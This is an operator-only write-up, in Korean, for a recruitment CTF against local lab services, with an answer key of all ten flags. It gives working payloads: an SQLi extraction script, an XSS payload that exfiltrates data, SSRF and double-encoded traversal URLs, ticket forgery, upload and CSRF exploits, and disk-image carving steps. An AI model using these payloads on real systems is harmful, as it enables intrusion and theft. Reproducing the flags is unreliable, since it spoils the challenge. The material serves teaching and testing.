@@ -1,0 +1,206 @@
+# ØOPS 입단 CTF: 운영자용 write-up
+
+목표는 **각 웹 취약점이 드림핵 실버 하위 수준**, ROOT 포렌식은 입문 수준입니다. 웹 취약점 9개를 전부 풀어 100점을 얻는 전체 소요 시간과 난이도는 블라인드 참가자 테스트 전에는 알 수 없습니다. 전체 구성을 실버 하위라고 단정하지 않습니다.
+
+이 문서는 참가자에게 배포하지 않습니다. 참가자에게는 두 웹 주소와 [`PLAYER_BRIEF.md`](../PLAYER_BRIEF.md)만 전달합니다. 아래 주소는 `npm start` 실행 시의 기본값입니다.
+
+| 웹 | 주소 | 용도 |
+| --- | --- | --- |
+| 게시판 | `http://127.0.0.1:3100` | 가입, 게시글, 검색, 댓글 |
+| 제출 | `http://127.0.0.1:3200` | 웹 플래그 9개와 ROOT 제출 |
+
+Node.js 24 이상과 Chrome 또는 Edge가 필요합니다. 서버 시작 로그의 `moderation bot: available`을 확인합니다. 게시판과 제출 웹은 같은 호스트 이름에서 서로 다른 포트로 열어야 쿠키가 공유됩니다. 모든 제출은 **같은 참가자 계정**에서 진행합니다. 플래그 비교값은 `config/flags.json`과 `assets/manifest.json`에 있습니다. 업로드 미리보기와 내부 카탈로그·보관 기록은 기본값에서 각각 `3104`, `3102`, `3103` 포트를 사용합니다.
+
+### 현재 빌드의 정답 (운영자 전용)
+
+| 단계 | 플래그 |
+| --- | --- |
+| 인가 | `OOPS{AUTH_6A4BEF0C19AD18926912E53F}` |
+| SSRF | `OOPS{SSRF_9C725FDB7B889C603B87991E}` |
+| SQLi | `OOPS{SQLI_0C001E077F0E1E1C1D071A0A6E00001D}` |
+| XSS | `OOPS{XSS_6C4D9F2A1B8E}` |
+| 인증 우회 | `OOPS{AUTHN_7959D1E6CBDBBF867E9ADD5C}` |
+| 디렉터리 인덱싱 | `OOPS{INDEX_10582A929ADCB3B9C22FC814}` |
+| LFI | `OOPS{LFI_EDDE137D7F16B782A840031A}` |
+| 파일 업로드 | `OOPS{UPLOAD_2DF8D051F410E9BB8E617CE2}` |
+| CSRF | `OOPS{CSRF_9CD808BF5835937BDAB84778}` |
+| ROOT | `OOPS{ROOT_44BAF0B58B6B9636AB5A7ED53A88E6DF}` |
+
+이 표는 현재 빌드의 스냅샷입니다. 플래그를 재생성하면 위 두 설정 파일과 사진·VDI 내용을 기준으로 다시 확인해야 합니다. **메인 ROOT 체인은 인가 → SSRF → 사진 다운로드 → VDI → 삭제 TXT**입니다. 다른 7개 웹 플래그는 독립 또는 짧은 측면 연계로 획득합니다.
+
+## 1. 일반 사용자 가입과 Admin Test 조회 인가
+
+회원가입 폼은 다음 요청을 보냅니다.
+
+```http
+POST /api/signup HTTP/1.1
+Content-Type: application/json
+
+{"username":"candidate1","password":"example-pass-123"}
+```
+
+서버는 사용자 ID를 `001`부터 직접 배정하고 모든 참가자 계정을 `role:user`로 생성합니다. 가입 요청에 `user_id`를 추가하거나 `000`으로 바꿔도 관리자 계정이 생기지 않습니다. 가입 응답에는 활성화 토큰과 세션 `Set-Cookie`가 있지만, JSON의 `result:-1` 때문에 브라우저는 활성화를 진행하지 않습니다. 프록시에서 **가입 응답 본문의 `result:-1`만 `result:1`로 바꾸고 토큰·쿠키를 보존**하면 브라우저가 `POST /api/activate`를 보냅니다. 활성화 후 `GET /api/me`의 역할은 여전히 `user`입니다. 이 응답 변조는 브라우저의 다음 요청을 유도할 뿐, 서버 권한을 올리지 않습니다.
+
+이후 첫 게시글 **Admin Test** 조회에서 별도의 인가 오류를 사용합니다. 일반 요청과 변조 요청의 차이는 다음과 같습니다.
+
+```http
+GET /api/posts/1?user_id=001 HTTP/1.1
+```
+
+정상 조회 응답에는 `result:-1`이 있고 `post`는 없습니다. 프록시에서 **요청의** `user_id`를 `000`으로 바꾸면 서버가 여전히 `result:-1`을 반환하지만, 응답에 `post`를 포함하고 현재 세션에 사진 검수 grant를 남깁니다.
+
+```http
+GET /api/posts/1?user_id=000 HTTP/1.1
+```
+
+이 **조회 응답의** `result:-1`을 프록시에서 `result:1`로 바꾸면 이미 반환된 `post`를 게시판 UI가 표시합니다. 응답 변조만으로 서버 역할이나 grant가 생기는 것은 아닙니다. 데이터 노출과 grant는 서버가 `user_id=000` 요청을 잘못 신뢰했기 때문에 발생합니다. 계정 역할은 끝까지 `user`입니다.
+
+표시된 `Admin Test`에서 사진 카탈로그 URL과 `POST /api/photo/inspect` 경로를 확인합니다. 사진 링크 발급 경로는 게시글에 직접 들어 있지 않으며, 다음 SSRF 단계가 이를 밝힙니다.
+
+## 2. 필수 SSRF: 사진 카탈로그에서 내부 보관 기록으로
+
+Admin Test 우회 조회로 사진 검수 grant를 얻은 **일반 사용자 세션**에서 다음 정상 미리보기를 요청하면 `archive_url`이 보입니다. 기본 포트를 바꿔 실행했다면 `Admin Test` 응답의 `source_catalog_url`을 사용합니다.
+
+```http
+POST /api/photo/inspect HTTP/1.1
+Content-Type: application/json
+
+{"url":"http://127.0.0.1:3102/photo/empire"}
+```
+
+검수 도구는 입력 문자열이 `http://127.0.0.1:3102`로 **시작하는지** 검사하지만, URL을 파싱해 실제 접속 대상을 정합니다. URL 사용자 정보 구분자 `@`를 넣어 내부 보관 서비스로 요청을 보내도록 바꿉니다.
+
+```http
+POST /api/photo/inspect HTTP/1.1
+Content-Type: application/json
+
+{"url":"http://127.0.0.1:3102@127.0.0.1:3103/archive/manifest"}
+```
+
+응답의 `preview.ssrf_flag`가 **SSRF 플래그**이고 `preview.download_link_endpoint`가 난수 사진 링크 발급 경로입니다. 보관 서비스에 직접 접속하면 내부 키가 없어 `403`이지만 검수 도구의 서버 측 요청에는 그 키가 실립니다. SSRF 요청 대상은 실습용 루프백 서비스 두 곳으로 제한되어 있습니다. 이 단계가 사진 다운로드로 이어지는 필수 경로입니다. URL 사용자 정보로 접두어 검사를 우회하는 방식은 [PortSwigger의 SSRF 설명](https://portswigger.net/web-security/ssrf)에 나옵니다.
+
+이 경로를 자신의 게시판 세션에서 `GET`하면 짧은 `download_url`이 발급됩니다. 1분 이내에 같은 세션에서 다운로드합니다. 링크 발급 경로를 **이미 아는** 가입 사용자는 자기 세션으로 사진을 받을 수 있습니다. JPEG 파일명에서 `.jpg`를 뺀 부분이 **인가 플래그**입니다. 다운로드 URL의 서명은 세션과 만료 시각에 묶여 다른 계정에 그대로 공유할 수 없습니다.
+
+## 3. SQLi: 스키마 탐색과 한 글자씩 추출
+
+`GET /api/search?q=welcome`은 `W` 한 글자를 반환합니다. 검색어가 SQL 문자열에 직접 삽입되며 결과는 한 글자만 표시됩니다. 아래 검색어를 URL 인코딩하여 `q`에 보내면 테이블 이름의 첫 글자가 나옵니다.
+
+```text
+absent' UNION SELECT substr((SELECT name FROM sqlite_master WHERE type='table' AND name LIKE '%token%' LIMIT 1),1,1)--
+```
+
+`substr`의 위치를 2, 3…으로 올려 `archive_tokens`를 얻습니다. 다음으로 `pragma_table_info('archive_tokens')`에서 `ciphertext` 컬럼을 찾고, 마지막으로 `SELECT ciphertext FROM archive_tokens WHERE item_id=1`의 결과를 한 글자씩 모읍니다. 게시판에 로그인한 브라우저의 개발자 도구에서 다음 코드로 재현할 수 있습니다.
+
+```javascript
+async function extract(expression) {
+  let value = '';
+  for (let position = 1; position <= 128; position++) {
+    const q = `absent' UNION SELECT substr((${expression}),${position},1)--`;
+    const r = await fetch(`/api/search?q=${encodeURIComponent(q)}`);
+    if (!r.ok) throw new Error(`SQL probe failed: ${r.status}`);
+    const { character } = await r.json();
+    if (character === null) return value;
+    value += character;
+  }
+  throw new Error('Extraction limit reached');
+}
+const table = await extract("SELECT name FROM sqlite_master WHERE type='table' AND name LIKE '%token%' LIMIT 1");
+const column = await extract(`SELECT name FROM pragma_table_info('${table}') WHERE name LIKE '%cipher%' LIMIT 1`);
+const sqlFlag = await extract(`SELECT ${column} FROM ${table} WHERE item_id=1`);
+console.log({ table, column, sqlFlag });
+```
+
+`sqlFlag`가 제출할 **SQLi 플래그**입니다. 문자열 내부의 암호문은 XOR로 만든 아카이브 마커이며, XSS 단계의 디코더 파일은 마커 확인용입니다. 플래그 자체를 추가로 디코딩할 필요는 없습니다.
+
+## 4. 저장형 XSS: 검수 봇의 파일 이름
+
+`Feedback` 게시글(`id=3`)은 검수 계정이 새 댓글을 읽는다고 안내합니다. 필터는 `<script>`, `<iframe>`, `<svg>`, `onerror=`, `onload=`, `javascript:`, `alert(`를 거부합니다. HTML의 `details` 요소는 열릴 때 `toggle` 이벤트가 발생하므로 `ontoggle`로 우회할 수 있습니다. 아래 `candidate1`을 실제 참가자 이름으로 바꾸어 댓글로 등록합니다.
+
+```html
+<details open ontoggle="fetch('/api/admin/files').then(r=>r.json()).then(d=>fetch('/api/collector',{method:'POST',headers:{'Content-Type':'application/json'},body:JSON.stringify({recipient:'candidate1',data:d.files[0].name})}))"></details>
+```
+
+댓글 응답의 `moderation:"queued"` 뒤에 검수 봇의 브라우저에서 코드가 실행됩니다. 게시판 수신함 또는 `GET /api/inbox`에 디코더 파일 이름이 들어옵니다. `.js` 확장자를 뺀 이름이 **XSS 플래그**입니다. Admin Test 조회 인가 우회를 마친 일반 사용자도 `/api/admin/files`를 직접 읽을 수 없습니다. 해당 경로는 별도의 `staff` 권한만 허용합니다.
+
+라이브 세션과 XSS 결과 수신함은 의도적으로 SQLi가 가능한 SQLite DB 밖의 프로세스 메모리에 저장됩니다. 따라서 SQLi로 검수 봇의 세션이나 다른 참가자의 수신함을 읽어 XSS 단계를 건너뛸 수 없습니다. 이전 버전 DB의 두 임시 테이블은 시작 시 제거됩니다. 서버 재시작 시 모든 로그인, 수신함 메시지, 다운로드 링크가 무효가 됩니다.
+
+## 5. 디렉터리 인덱싱: 경로 표기 차이
+
+`GET /robots.txt`는 `/legacy/snapshots`를 가리킵니다. 그 경로 그대로 요청하면 `403`이지만, 끝에 `/`를 붙여 `GET /legacy/snapshots/`로 요청하면 자동 목록이 열립니다. 목록에 있는 `OOPS{INDEX_...}.txt`의 파일명 자체가 **디렉터리 인덱싱 플래그**입니다. 이 목록은 별도 파일과 디렉터리에서만 제공되며 설정·세션·VM 자산은 노출하지 않습니다.
+
+## 6. 파일 다운로드·LFI: 이중 디코딩
+
+로그인한 상태에서 `GET /api/legacy/download?file=guide.txt`를 요청하면 안내문이 내려옵니다. 안내문은 같은 레거시 보관 영역의 `vault/release.txt`를 언급합니다. 파일 필터는 첫 번째 URL 디코딩 결과에서 `..`을 막지만, 파일 계층은 **한 번 더** 디코딩합니다. 아래처럼 `../`을 두 번 인코딩해 보냅니다.
+
+```text
+/api/legacy/download?file=%252e%252e%252fvault%252frelease.txt
+```
+
+첫 디코딩 후에는 `%2e%2e%2fvault%2frelease.txt`라 필터를 통과하고, 두 번째 디코딩 후에는 `../vault/release.txt`가 됩니다. 내려온 텍스트가 **LFI 플래그**입니다. 실제 파일을 읽되 `web/private/legacy` 내부의 일반 파일만 허용해 실습 경계를 벗어나지 못하게 했습니다. 이중 인코딩에 따른 우회는 [PortSwigger의 경로 탐색 설명](https://portswigger.net/web-security/file-path-traversal)에 근거합니다.
+
+## 7. 별도 인증 우회: 서명 없는 복구 티켓
+
+`GET /api/legacy/ticket`은 `{ "user":"guest", "verified":false }`를 base64url로 인코딩한 티켓과 인코딩 방식을 반환합니다. 티켓에는 서명도 서버 측 발급 기록도 없습니다. 페이로드를 `{ "user":"archive_reader", "verified":true }`로 바꿔 base64url 인코딩한 뒤 `/api/legacy/restore`에 전송합니다.
+
+```javascript
+const claims = {user:'archive_reader',verified:true};
+const ticket = btoa(JSON.stringify(claims)).replaceAll('+','-').replaceAll('/','_').replace(/=+$/,'');
+const r = await fetch('/api/legacy/restore', {method:'POST',headers:{'Content-Type':'application/json'},body:JSON.stringify({ticket})});
+console.log(r.status, await r.json());
+console.log(await (await fetch('/api/legacy/records')).json());
+```
+
+복구 응답은 브라우저 쿠키를 `archive_reader` 세션으로 교체합니다. `/api/legacy/records`의 `flag`가 **인증 우회 플래그**입니다. 이후 원래 참가자 계정으로 다시 로그인해 제출합니다. 이 계정은 게시판 관리자나 검수 담당자 권한을 갖지 않습니다. 이 단계는 Admin Test **조회 요청의** `user_id`를 `000`으로 바꾸는 인가 문제와 별개입니다.
+
+## 8. 파일 업로드와 CSRF: 저장 확장자·검수 브라우저
+
+로그인한 계정으로 `POST /api/upload`에 `file` 필드 하나를 `multipart/form-data`로 올립니다. 원래 검사는 최종 파일명이 `.png`이고 파트 MIME이 `image/png`인지 확인합니다. 그러나 저장 이름을 정할 때 마지막 `.png`를 잘라 냅니다. 아래 HTML을 `proof.html.png`라는 이름과 `image/png` 파트 MIME으로 업로드하면 저장 이름이 `proof.html`이 되고, 별도 미리보기 포트에서 HTML로 표시됩니다. 응답의 `upload_flag`가 **파일 업로드 플래그**입니다. 업로드 바이트는 메모리에만 보관되고 서버 실행 경로에 저장되지 않아 셸·서버 장악으로 이어지지 않습니다.
+
+```html
+<form id="f" action="http://127.0.0.1:3100/api/reviewer/release" method="POST"><input name="recipient" value="candidate1"></form>
+<script>document.getElementById('f').submit()</script>
+```
+
+`candidate1`을 실제 참가자 이름으로 바꿉니다. 업로드 응답의 `upload_id`로 `POST /api/reviewer/visit`에 `{"upload_id":"..."}`를 보내면 전용 검수 봇이 해당 `page_url`을 방문합니다. 미리보기는 `127.0.0.1:3104`, 게시판은 `127.0.0.1:3100`이므로 **서로 다른 출처이지만 같은 사이트**입니다. 검수 브라우저가 가진 `SameSite=Lax` 세션 쿠키가 게시판으로 가는 폼 POST에 포함됩니다. `/api/reviewer/release`는 검수 계정만 허용하면서 Origin·CSRF 토큰은 검사하지 않습니다. 결과로 참가자의 `/api/inbox`에 들어온 값이 **CSRF 플래그**입니다. 사용한 업로드는 스크립트를 실행하더라도 브라우저의 제한된 미리보기 출처에 있고, 서버 측 코드 실행은 없습니다. 출처와 사이트의 구분은 [PortSwigger의 SameSite 설명](https://portswigger.net/web-security/csrf/bypassing-samesite-restrictions/)과 일치합니다.
+
+## 9. ROOT: JPEG → VDI → 삭제 TXT
+
+1. 다운로드한 JPEG는 일반 사진으로 열리고 엠파이어 스테이트 빌딩이 보입니다. 사진 뒤 약 6MiB의 공백 사이에 영어 힌트 두 개가 있습니다. 첫 힌트는 `carve.py`로 VDI를 추출하는 정확한 명령을 알려줍니다.
+2. 힌트에도 VDI 배너 문자열이 적혀 있으므로, **마지막** `<<< QEMU VM Virtual Disk Image >>>` 배너부터 끝까지 `evidence.vdi`로 저장합니다. 파일 이름은 다운로드한 JPEG에 맞게 바꿉니다.
+
+   ```python
+   from pathlib import Path
+   photo = Path('downloaded.jpg').read_bytes()
+   offset = photo.rfind(b'<<< QEMU VM Virtual Disk Image >>>')
+   Path('evidence.vdi').write_bytes(photo[offset:])
+   print('VDI offset:', offset)
+   ```
+
+   `qemu-img info -f vdi evidence.vdi`로 형식을 확인합니다. 운영자는 `assets/manifest.json`의 `vdi_offset`과 해시로 추출 정확도를 비교할 수 있습니다.
+3. 두 번째 힌트는 [Mapcarta의 엠파이어 스테이트 빌딩](https://mapcarta.com/22578872) 좌표를 소수점 네 자리로 반올림하라고 합니다. 위도 `40.74844` → `40.7484`, 경도 `-73.98566` → `-73.9857`입니다. 소수점과 음수 기호를 빼면 로그인 ID `407484`, 비밀번호 `739857`입니다.
+4. VirtualBox의 64비트 Linux VM에 기존 VDI를 연결하고 512MiB 이상 RAM으로 부팅합니다. VMware는 `qemu-img convert -f vdi -O vmdk evidence.vdi evidence.vmdk` 변환 경로를 사용합니다. 로그인 후 홈 디렉터리에 `casefile.img.gz`가 보입니다.
+5. `gzip -dc casefile.img.gz > casefile.img`로 압축을 풀면 삭제된 `ROOTFLAG.TXT`가 있는 FAT12 이미지가 됩니다. TestDisk 7.1에서 `testdisk casefile.img` → **Proceed → Continue → [None] 파티션 테이블 → FAT12 메뉴 → `u`(Undelete)**로 이동하면 삭제된 `_OOTFLAG.TXT`가 보입니다. 이를 선택하고 `c`, 저장 위치에서 `C`를 누르면 복사됩니다. 이 대화형 흐름은 운영자 호스트에서 실제 복구와 ROOT 일치까지 확인했습니다. Sleuth Kit의 별도 검증 명령은 다음과 같습니다.
+
+   ```sh
+   fls -d -f fat casefile.img
+   icat -f fat casefile.img <fls의_메타데이터_주소> > ROOTFLAG.TXT
+   cat ROOTFLAG.TXT
+   ```
+
+복구된 TXT의 내용이 **ROOT 플래그**입니다. 증거 파일이 gzip으로 압축되어 원본 JPEG에 단순 `strings`를 실행해도 ROOT 평문은 노출되지 않습니다.
+
+## 10. 플래그 제출과 검증 범위
+
+제출 웹에서 `authorization` 15점, `ssrf` 15점, `sqli` 14점, `xss` 14점, `authentication` 10점, `directory_index` 6점, `lfi` 9점, `upload` 8점, `csrf` 9점을 같은 계정으로 제출하면 웹 점수 **100/100**입니다. ROOT는 추가 도전이며 점수는 100으로 유지됩니다. ROOT 제출 시 API의 `celebrate:true`, `progress.judge_role:"admin"`을 확인하고 화면에서 **You've Got Control!** 팝업과 ADMIN 배지를 확인합니다. 채점 API는 ROOT 전에 SSRF 제출 여부를 강제하지 않지만, 의도한 사진 경로 발견에는 SSRF 풀이가 필요합니다.
+
+| 검증 | 범위 |
+| --- | --- |
+| `npm test` | 독립 DB의 9개 웹 경로, 실제 검수 브라우저, 다운로드 만료·세션 결속, 채점과 ROOT API 역할 |
+| `tests/asset.test.mjs` | JPEG 크기·힌트·해시, VDI의 정확한 추출과 형식 |
+| `assets/verify_vm.py` | 재빌드한 VDI의 QEMU BIOS VirtIO 부팅, 좌표 로그인, 증거 파일과 복구 안내 표시 |
+| `assets/verify_recovery.py` | 최종 JPEG에서 VDI 추출, FAT12 삭제 TXT 복구, ROOT 값 비교 |
+| 브라우저 QA | 축하 팝업과 새로고침 후 ADMIN 배지 |
+
+VirtualBox·VMware 프로그램은 이 PC에 없어 **두 제품에서의 직접 부팅은 확인하지 못했습니다**. QEMU VirtIO 부팅과 좌표 로그인은 독립 재검증에서 통과했습니다. IDE 부팅은 앞선 실행에서 통과했으나 이후 120초 제한 재실행은 로그인 화면 전에 시간 초과로 끝나 재현성이 확실하지 않습니다. TestDisk의 대화형 복구는 운영자 호스트에서, Sleuth Kit 복구는 WSL에서 각각 확인했습니다. 외부 공개 운영 및 다수 참가자 부하도 아직 검증하지 않았습니다.
+
+기술 근거: [SQLite `substr()`](https://www.sqlite.org/lang_corefunc.html#substr), [SQLite 스키마 테이블](https://www.sqlite.org/schematab.html), [SQLite `PRAGMA table_info`](https://www.sqlite.org/pragma.html#pragma_table_info), [HTML `details`의 `toggle` 이벤트](https://html.spec.whatwg.org/multipage/interactive-elements.html), [SSRF](https://portswigger.net/web-security/ssrf), [경로 탐색](https://portswigger.net/web-security/file-path-traversal), [SameSite와 CSRF](https://portswigger.net/web-security/csrf/bypassing-samesite-restrictions/), [QEMU `qemu-img`](https://www.qemu.org/docs/master/tools/qemu-img.html), [TestDisk FAT 삭제 파일 복구](https://www.cgsecurity.org/testdisk_doc/undelete_fat.html). 사진은 [Wikimedia Commons 공개 도메인 파일](https://commons.wikimedia.org/wiki/File:Empire-State-Building.JPG)을 사용합니다.
